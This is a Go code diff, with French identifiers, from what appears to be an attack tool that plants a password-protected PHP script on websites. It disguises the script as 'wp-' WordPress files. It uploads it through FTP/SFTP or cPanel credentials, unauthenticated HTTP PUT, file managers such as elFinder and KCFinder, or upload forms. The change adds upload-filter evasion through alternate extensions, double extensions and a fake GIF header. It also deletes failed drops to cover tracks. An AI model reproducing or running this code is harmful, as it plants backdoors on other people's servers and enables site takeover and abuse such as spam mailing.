@@ -26,6 +26,32 @@ type Preuves struct {
 	Secret      string
 }
 
+// Essai associe un nom de fichier a une charge utile.
+type Essai struct {
+	Nom     string
+	Contenu []byte
+}
+
+// chargeGIF prefixe un en-tete GIF pour les serveurs qui verifient le type MIME.
+func chargeGIF(motDePasse string) []byte {
+	return append([]byte("GIF89a\n"), Charge(motDePasse)...)
+}
+
+// essais liste les noms et charges essayes, de la forme la plus directe aux
+// contournements de filtre.
+func essais(motDePasse string) []Essai {
+	base := "wp-" + strings.ToLower(motDePasse[:6])
+	noms := []string{base + ".php", base + ".phtml", base + ".php5", base + ".phar", base + ".php.jpg"}
+	liste := make([]Essai, 0, len(noms)+2)
+	for _, nom := range noms {
+		liste = append(liste, Essai{Nom: nom, Contenu: Charge(motDePasse)})
+	}
+	for _, nom := range []string{base + ".php", base + ".php.jpg"} {
+		liste = append(liste, Essai{Nom: nom, Contenu: chargeGIF(motDePasse)})
+	}
+	return liste
+}
+
 // Deployer dépose la charge utile sous un nom discret, la vérifie et renvoie
 // le lien protégé.
 func Deployer(ctx context.Context, cible string, preuves Preuves) (string, error) {
@@ -33,27 +59,31 @@ func Deployer(ctx context.Context, cible string, preuves Preuves) (string, error
 		return "", fmt.Errorf("identifiants FTP incomplets")
 	}
 	motDePasse := MotDePasse()
-	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
-	contenu := Charge(motDePasse)
-	chemin, err := ftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, true, nom, contenu)
-	if err != nil {
-		chemin, err = ftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, false, nom, contenu)
+	var derniere error
+	for _, essai := range essais(motDePasse) {
+		chemin, err := ftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, true, essai.Nom, essai.Contenu)
 		if err != nil {
-			erreurFTP := err
-			chemin, err = sftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, nom, contenu)
+			chemin, err = ftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, false, essai.Nom, essai.Contenu)
 			if err != nil {
-				return "", fmt.Errorf("ftp (%v) puis sftp (%w)", erreurFTP, err)
+				chemin, err = sftp.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, essai.Nom, essai.Contenu)
+				if err != nil {
+					derniere = err
+					continue
+				}
 			}
 		}
-	}
-	lien := Schema + "://" + cible + chemin + "?pass=" + url.QueryEscape(motDePasse)
-	if err := verifier(ctx, lien); err != nil {
-		lien = "http://" + cible + chemin + "?pass=" + url.QueryEscape(motDePasse)
+		lien := Schema + "://" + cible + chemin + "?pass=" + url.QueryEscape(motDePasse)
 		if err := verifier(ctx, lien); err != nil {
-			return "", fmt.Errorf("dépôt effectué mais script muet: %w", err)
+			lien = "http://" + cible + chemin + "?pass=" + url.QueryEscape(motDePasse)
+			if err := verifier(ctx, lien); err != nil {
+				derniere = err
+				Supprimer(preuves, chemin)
+				continue
+			}
 		}
+		return lien, nil
 	}
-	return lien, nil
+	return "", fmt.Errorf("depot FTP/SFTP impossible: %w", derniere)
 }
 
 // verifier réessaie quelques instants: le fichier n'est pas toujours visible
@@ -117,22 +147,23 @@ func Supprimer(preuves Preuves, chemin string) {
 // aucun identifiant.
 func DeployerPUT(ctx context.Context, cible, chemin string) (string, error) {
 	motDePasse := MotDePasse()
-	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
-	chemin = strings.TrimSuffix(chemin, "/") + "/" + nom
 	var derniere error
-	for _, schema := range []string{"https", "http"} {
-		adresse := schema + "://" + cible + chemin
-		if err := ecrirePUT(ctx, adresse, Charge(motDePasse)); err != nil {
-			derniere = err
-			continue
+	for _, essai := range essais(motDePasse) {
+		distant := strings.TrimSuffix(chemin, "/") + "/" + essai.Nom
+		for _, schema := range []string{"https", "http"} {
+			adresse := schema + "://" + cible + distant
+			if err := ecrirePUT(ctx, adresse, essai.Contenu); err != nil {
+				derniere = err
+				continue
+			}
+			lien := adresse + "?pass=" + url.QueryEscape(motDePasse)
+			if err := verifier(ctx, lien); err != nil {
+				derniere = err
+				supprimerPUT(cible, distant, schema)
+				continue
+			}
+			return lien, nil
 		}
-		lien := adresse + "?pass=" + url.QueryEscape(motDePasse)
-		if err := verifier(ctx, lien); err != nil {
-			derniere = err
-			supprimerPUT(cible, chemin, schema)
-			continue
-		}
-		return lien, nil
 	}
 	return "", fmt.Errorf("depot PUT impossible: %w", derniere)
 }
@@ -179,30 +210,30 @@ func SupprimerPUT(cible, chemin string) {
 	}
 }
 
-// Envoyer déclenche un envoi via le lien d'un mailer déployé.
 // DeployerEndpoint depose la charge utile via un gestionnaire de fichiers
 // (elFinder, KCFinder, FCKeditor), sans aucun identifiant.
 func DeployerEndpoint(ctx context.Context, cible, chemin, typeVecteur string) (string, error) {
 	motDePasse := MotDePasse()
-	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
 	var derniere error
-	for _, schema := range []string{"https", "http"} {
-		adresse := schema + "://" + cible + chemin
-		depose, err := upload.DeposerEndpoint(ctx, typeVecteur, adresse, nom, Charge(motDePasse))
-		if err != nil {
-			derniere = err
-			continue
+	for _, essai := range essais(motDePasse) {
+		for _, schema := range []string{"https", "http"} {
+			adresse := schema + "://" + cible + chemin
+			depose, err := upload.DeposerEndpoint(ctx, typeVecteur, adresse, essai.Nom, essai.Contenu)
+			if err != nil {
+				derniere = err
+				continue
+			}
+			if !strings.HasPrefix(depose, "/") {
+				depose = "/" + depose
+			}
+			lien := schema + "://" + cible + depose + "?pass=" + url.QueryEscape(motDePasse)
+			if err := verifier(ctx, lien); err != nil {
+				derniere = err
+				upload.SupprimerEndpoint(cible, chemin, depose, typeVecteur)
+				continue
+			}
+			return lien, nil
 		}
-		if !strings.HasPrefix(depose, "/") {
-			depose = "/" + depose
-		}
-		lien := schema + "://" + cible + depose + "?pass=" + url.QueryEscape(motDePasse)
-		if err := verifier(ctx, lien); err != nil {
-			derniere = err
-			upload.SupprimerEndpoint(cible, chemin, depose, typeVecteur)
-			continue
-		}
-		return lien, nil
 	}
 	return "", fmt.Errorf("depot %s impossible: %w", typeVecteur, derniere)
 }
@@ -253,20 +284,26 @@ func DeployerCPanel(ctx context.Context, cible string, preuves Preuves) (string,
 		return "", fmt.Errorf("identifiants cPanel incomplets")
 	}
 	motDePasse := MotDePasse()
-	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
-	chemin, err := cpanel.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, "/public_html", nom, Charge(motDePasse))
-	if err != nil {
-		return "", err
-	}
-	relatif := strings.TrimPrefix(chemin, "/public_html")
-	lien := Schema + "://" + cible + relatif + "?pass=" + url.QueryEscape(motDePasse)
-	if err := verifier(ctx, lien); err != nil {
-		lien = "http://" + cible + relatif + "?pass=" + url.QueryEscape(motDePasse)
-		if err := verifier(ctx, lien); err != nil {
-			return "", fmt.Errorf("dépôt effectué mais script muet: %w", err)
+	var derniere error
+	for _, essai := range essais(motDePasse) {
+		chemin, err := cpanel.Deposer(preuves.Hote, preuves.Utilisateur, preuves.Secret, "/public_html", essai.Nom, essai.Contenu)
+		if err != nil {
+			derniere = err
+			continue
 		}
+		relatif := strings.TrimPrefix(chemin, "/public_html")
+		lien := Schema + "://" + cible + relatif + "?pass=" + url.QueryEscape(motDePasse)
+		if err := verifier(ctx, lien); err != nil {
+			lien = "http://" + cible + relatif + "?pass=" + url.QueryEscape(motDePasse)
+			if err := verifier(ctx, lien); err != nil {
+				derniere = err
+				SupprimerCPanel(preuves, relatif)
+				continue
+			}
+		}
+		return lien, nil
 	}
-	return lien, nil
+	return "", fmt.Errorf("depot cPanel impossible: %w", derniere)
 }
 
 // SupprimerCPanel efface un dépôt précédent par l'API cPanel.
@@ -301,16 +338,22 @@ func DeployerFormulaire(ctx context.Context, cible, cheminPage string) (string, 
 		return "", fmt.Errorf("aucun formulaire d'envoi de fichier")
 	}
 	motDePasse := MotDePasse()
-	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
-	depose, err := upload.Deposer(ctx, formulaires[0], nom, Charge(motDePasse))
-	if err != nil {
-		return "", err
+	var derniere error
+	for _, essai := range essais(motDePasse) {
+		depose, err := upload.Deposer(ctx, formulaires[0], essai.Nom, essai.Contenu)
+		if err != nil {
+			derniere = err
+			continue
+		}
+		lien := depose + "?pass=" + url.QueryEscape(motDePasse)
+		if err := verifier(ctx, lien); err != nil {
+			derniere = err
+			SupprimerFormulaire(lien)
+			continue
+		}
+		return lien, nil
 	}
-	lien := depose + "?pass=" + url.QueryEscape(motDePasse)
-	if err := verifier(ctx, lien); err != nil {
-		return "", fmt.Errorf("fichier déposé mais script muet: %w", err)
-	}
-	return lien, nil
+	return "", fmt.Errorf("depot par formulaire impossible: %w", derniere)
 }
 
 // SupprimerFormulaire efface un dépôt par le script lui-même.
